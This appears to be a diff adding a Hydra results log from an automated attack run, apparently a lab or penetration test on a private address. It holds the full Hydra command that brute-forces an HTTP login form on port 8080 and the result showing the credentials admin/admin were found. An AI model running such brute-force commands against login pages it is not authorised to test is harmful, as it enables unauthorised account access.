@@ -1,0 +1,2 @@
+# Hydra v9.8dev run at 2026-12-03 07:20:09 on 192.168.100.236 http-post-form (hydra -L /tmp/tmp.8JzPppIzIX -P /tmp/tmp.ngNrUWSyeH -s 8080 -f -o runs/attack/sa-c1-4-20261203T001957Z/hydra-20261203T002003Z.txt 192.168.100.236 http-post-form /login:username=^USER^&password=^PASS^:1=:F=Username atau password salah)
+[8080][http-post-form] host: 192.168.100.236   login: admin   password: admin
